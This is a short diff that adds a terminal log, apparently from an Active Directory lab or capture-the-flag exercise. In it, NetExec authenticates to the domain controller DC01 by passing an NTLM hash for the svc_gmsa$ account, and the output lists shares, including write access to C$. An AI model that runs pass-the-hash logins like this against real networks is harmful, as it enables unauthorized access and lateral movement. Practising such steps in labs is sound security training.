@@ -1,0 +1,12 @@
+$ nxc smb 10.1.239.67 -u 'svc_gmsa$' -H b8696283f6628ac0ccee1434a519ba06 --shares
+SMB                      10.1.239.67     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:kitsune.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB                      10.1.239.67     445    DC01             [+] kitsune.local\svc_gmsa$:b8696283f6628ac0ccee1434a519ba06 
+SMB                      10.1.239.67     445    DC01             [*] Enumerated shares
+SMB                      10.1.239.67     445    DC01             Share           Permissions            Remark
+SMB                      10.1.239.67     445    DC01             -----           -----------            ------
+SMB                      10.1.239.67     445    DC01             ADMIN$          READ                   Remote Admin
+SMB                      10.1.239.67     445    DC01             C$              READ,WRITE (SUBDIR)    Default share
+SMB                      10.1.239.67     445    DC01             Files           READ,WRITE             Global file share
+SMB                      10.1.239.67     445    DC01             IPC$            READ                   Remote IPC
+SMB                      10.1.239.67     445    DC01             NETLOGON        READ                   Logon server share 
+SMB                      10.1.239.67     445    DC01             SYSVOL          READ                   Logon server share 
